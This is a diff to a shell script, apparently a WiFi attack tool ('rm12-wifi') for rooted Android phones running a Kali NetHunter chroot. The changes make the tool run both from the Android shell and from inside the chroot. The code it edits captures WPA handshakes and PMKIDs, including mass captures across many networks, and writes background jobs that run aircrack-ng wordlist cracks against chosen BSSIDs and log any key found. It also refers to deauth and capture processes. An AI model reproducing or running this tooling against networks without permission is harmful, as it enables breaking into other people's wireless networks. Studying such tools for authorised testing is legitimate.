@@ -15,6 +15,13 @@ is_chroot() {
     [ -f /etc/debian_version ] || [ ! -x /system/bin/cmd ]
 }
 
+# Host-side prefix for chroot files. When we run ON Android, the Kali rootfs is
+# under $CHROOT and tools must be entered with `chroot`. When we run INSIDE the
+# Kali chroot (NetHunter terminal), those same files are at their bare path and
+# tools run directly, so the prefix collapses to "". Everything that touches a
+# chroot file uses ${HOSTPFX}<path> so one script works in both worlds.
+if is_chroot; then HOSTPFX=""; else HOSTPFX="$CHROOT"; fi
+
 run_android_cmd() {
     if is_chroot; then
         if command -v nsenter >/dev/null 2>&1; then
@@ -379,7 +386,7 @@ cmd_managed() {
 cmd_cleanup() {
     echo "[*] rm12-wifi cleanup — stopping ALL recon (capture / deauth / crack)..."
     stop_recon_procs
-    rm -f "$CHROOT"/root/.ckjob_*.cap 2>/dev/null || true
+    rm -f "${HOSTPFX}"/root/.ckjob_*.cap 2>/dev/null || true
     cmd_managed
     echo "[OK] Cleanup complete — only recon processes were touched, nothing system-level."
 }
@@ -678,7 +685,7 @@ cmd_safety() {
 # Run from the Android (root) shell; chroot tools are invoked via run_chroot.
 # ===========================================================================
 CHROOT_HS="/root/rm12hs"
-SCAN_CSV="$CHROOT$CHROOT_HS/scan-01.csv"
+SCAN_CSV="${HOSTPFX}$CHROOT_HS/scan-01.csv"
 APS_TMP="/data/local/tmp/.rm12_aps"
 SDCARD_CAP="/sdcard/RM12/captured"
 
@@ -705,7 +712,13 @@ run_chroot() {
     # 2>/dev/null in the command runs — so a redirect can never create a regular
     # file in its place. The guard uses no /dev/null redirect itself.
     ensure_devnull
-    chroot "$CHROOT" /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root TERM=dumb TMPDIR=/root/rm12hs sh -c "[ -c /dev/null ] || { rm -f /dev/null; mknod -m 666 /dev/null c 1 3; chmod 666 /dev/null; }; mkdir -p /root/rm12hs 2>/dev/null; $1"
+    if is_chroot; then
+        # Already inside Kali (NetHunter terminal): run the tools directly.
+        # Nesting another chroot here would fail — $CHROOT does not exist from in here.
+        /usr/bin/env TMPDIR=/root/rm12hs sh -c "[ -c /dev/null ] || { rm -f /dev/null; mknod -m 666 /dev/null c 1 3; chmod 666 /dev/null; }; mkdir -p /root/rm12hs 2>/dev/null; $1"
+    else
+        chroot "$CHROOT" /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root TERM=dumb TMPDIR=/root/rm12hs sh -c "[ -c /dev/null ] || { rm -f /dev/null; mknod -m 666 /dev/null c 1 3; chmod 666 /dev/null; }; mkdir -p /root/rm12hs 2>/dev/null; $1"
+    fi
 }
 
 # Enter monitor+TX with a GUARANTEED-live RX path.
@@ -731,8 +744,11 @@ default_wordlist() {
 
 # Persisted wordlist choice (on /data, survives reboot) and the handshake index
 # that `crack` selects from. Both live on persistent flash, not tmpfs.
-WL_CONF="/data/local/tmp/.rm12_wordlist"
-HS_LIST="/data/local/tmp/.rm12_hslist"
+# State dir must exist in BOTH worlds. /data/local/tmp exists on Android but NOT
+# inside the Kali chroot, where /root is always present. rfctl computes the same.
+if is_chroot; then RM12_STATE="/root"; else RM12_STATE="/data/local/tmp"; fi
+WL_CONF="$RM12_STATE/.rm12_wordlist"
+HS_LIST="$RM12_STATE/.rm12_hslist"
 
 # The chroot wordlist to use: the saved choice if it still exists, else the
 # first sensible default found in the chroot.
@@ -841,7 +857,7 @@ cmd_crack() {
     bssid=$(echo "$base" | sed -n 's/^hs_.*_\([0-9A-Fa-f-]\{17\}\)_[0-9-]*\.cap$/\1/p' | tr '-' ':')
     cc="$CHROOT_HS/.crackme.cap"
     run_chroot "mkdir -p $CHROOT_HS" >/dev/null 2>&1
-    cp "$path" "$CHROOT$cc" 2>/dev/null || { echo "[!] Could not stage cap into chroot."; return 1; }
+    cp "$path" "${HOSTPFX}$cc" 2>/dev/null || { echo "[!] Could not stage cap into chroot."; return 1; }
     echo ""
     echo "[*] Cracking: $base"
     [ -n "$bssid" ] && echo "    BSSID   : $bssid"
@@ -897,27 +913,38 @@ crack_bg() {   # bssid savedcap(android) wordlist(chroot) nicename
     # N full-CPU cracks in parallel. On an 8-core phone 2 cores for cracking leaves
     # 6 for the UI; override with RM12_CRACK_CORES.
     cores="${RM12_CRACK_CORES:-2}"
+    # Context-aware launch: on Android we wrap the crack in `chroot`, keep scratch
+    # on /data (persistent) and use the Android shell; INSIDE the Kali chroot the
+    # tools run directly, scratch lives in /root/rm12hs, and the shell is /bin/sh.
+    local ckdir cksheb ckrun
+    if is_chroot; then
+        ckdir="/root/rm12hs"; cksheb="#!/bin/sh"; ckrun=""
+    else
+        ckdir="/data/local/tmp"; cksheb="#!/system/bin/sh"
+        ckrun="chroot $CHROOT /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root "
+    fi
+    mkdir -p "$ckdir" 2>/dev/null
     ts=$(date +%Y%m%d-%H%M%S)
     job="/root/.ckjob_${ts}.cap"
     log="$SDCARD_CAP/crack_${nm}_${ts}.log"
-    cp "$acap" "$CHROOT$job" 2>/dev/null || return 1
+    cp "$acap" "${HOSTPFX}$job" 2>/dev/null || return 1
     case "$wl" in
         *.gz) launcher="zcat '$wl' | nice -n 19 aircrack-ng -p $cores -w - -b $bssid '$job' 2>/dev/null" ;;
         *)    launcher="nice -n 19 aircrack-ng -p $cores -w '$wl' -b $bssid '$job' 2>/dev/null" ;;
     esac
-    runner="/data/local/tmp/.rm12crack_${ts}_$$.sh"
+    runner="$ckdir/.rm12crack_${ts}_$$.sh"
     {
-        echo '#!/system/bin/sh'
+        echo "$cksheb"
         echo "echo \"[crack] queued \$(date)  net=$nm\" > '$log'"
         # serialize: only one crack runs at a time (others wait on the lock)
-        echo "L=/data/local/tmp/.rm12crack.lock; t=0"
+        echo "L=$ckdir/.rm12crack.lock; t=0"
         echo "while ! mkdir \"\$L\" 2>/dev/null; do t=\$((t+1)); [ \$t -gt 1800 ] && break; sleep 2; done"
         echo "trap 'rmdir \"\$L\" 2>/dev/null' EXIT INT TERM"
         echo "echo \"[crack] start \$(date)  bssid=$bssid  wordlist=$(basename "$wl")  (cores=$cores nice=19 serialized)\" >> '$log'"
-        echo "chroot $CHROOT /usr/bin/env -i PATH=/usr/sbin:/usr/bin:/sbin:/bin HOME=/root sh -c \"$launcher\" 2>/dev/null | grep -iE 'KEY FOUND|Passphrase not' >> '$log'"
+        echo "${ckrun}sh -c \"$launcher\" 2>/dev/null | grep -iE 'KEY FOUND|Passphrase not' >> '$log'"
         echo "grep -qi 'KEY FOUND' '$log' || echo '[crack] key not in wordlist' >> '$log'"
         echo "echo \"[crack] done \$(date)\" >> '$log'"
-        echo "rm -f '$CHROOT$job' '$runner'"
+        echo "rm -f '${HOSTPFX}$job' '$runner'"
     } > "$runner"
     chmod 755 "$runner" 2>/dev/null
     if command -v setsid >/dev/null 2>&1; then
@@ -1015,7 +1042,7 @@ capture_hs() {   # bssid channel essid [wordlist]
         nm=$(echo "${essid:-net}" | tr -c 'A-Za-z0-9.-' '_' | tr -s '_' | sed 's/_*$//' | cut -c1-24)
         out="$SDCARD_CAP/hs_${nm}_$(echo "$bssid" | tr ':' '-')_$(date +%Y%m%d-%H%M%S).cap"
         run_chroot "wpaclean $CHROOT_HS/hs-clean.cap $CHROOT_HS/hs-01.cap >/dev/null 2>&1 || cp $CHROOT_HS/hs-01.cap $CHROOT_HS/hs-clean.cap"
-        cp "$CHROOT$CHROOT_HS/hs-clean.cap" "$out" 2>/dev/null || cp "$CHROOT$CHROOT_HS/hs-01.cap" "$out" 2>/dev/null
+        cp "${HOSTPFX}$CHROOT_HS/hs-clean.cap" "$out" 2>/dev/null || cp "${HOSTPFX}$CHROOT_HS/hs-01.cap" "$out" 2>/dev/null
         echo "[OK] Saved -> $out"
         analyze_hs "$CHROOT_HS/hs-01.cap" "$bssid" "$essid"
         # Cracking is OPT-IN. By default we save & stop; the human cracks it when
@@ -1061,7 +1088,7 @@ capture_all() {   # [wordlist]
     echo "=== MASS RESULT: ${total:-0} network(s) with a usable handshake/PMKID ==="
     [ "${total:-0}" -eq 0 ] 2>/dev/null && { echo "[!] Nothing usable captured."; return 1; }
     out="$SDCARD_CAP/MassHS_$(date +%Y%m%d-%H%M%S).cap"
-    cp "$CHROOT$CHROOT_HS/mass-01.cap" "$out" 2>/dev/null
+    cp "${HOSTPFX}$CHROOT_HS/mass-01.cap" "$out" 2>/dev/null
     echo "[OK] Combined capture saved -> $out"
     [ -z "$wl" ] && wl="$(default_wordlist)"
     # Per-network validate + crack
@@ -1131,10 +1158,10 @@ cmd_hs_check() {   # capfile [bssid] [essid]
     case "$cf" in
         "$CHROOT"/*)         cc=${cf#"$CHROOT"} ;;
         /root/*|/tmp/*)      cc="$cf" ;;
-        /sdcard/*|/storage/*) cp "$cf" "$CHROOT/root/.rm12check.cap" 2>/dev/null; cc="/root/.rm12check.cap" ;;
+        /sdcard/*|/storage/*) cp "$cf" "${HOSTPFX}/root/.rm12check.cap" 2>/dev/null; cc="/root/.rm12check.cap" ;;
         /*)                  cc="$cf" ;;
-        *) if   [ -f "$CHROOT$CHROOT_HS/$cf" ]; then cc="$CHROOT_HS/$cf";
-           elif [ -f "$CHROOT/root/hs/$cf" ];   then cc="/root/hs/$cf";
+        *) if   [ -f "${HOSTPFX}$CHROOT_HS/$cf" ]; then cc="$CHROOT_HS/$cf";
+           elif [ -f "${HOSTPFX}/root/hs/$cf" ];   then cc="/root/hs/$cf";
            else cc="$cf"; fi ;;
     esac
     run_chroot "[ -f '$cc' ]" || { echo "[!] cap not found: $cf"; return 1; }
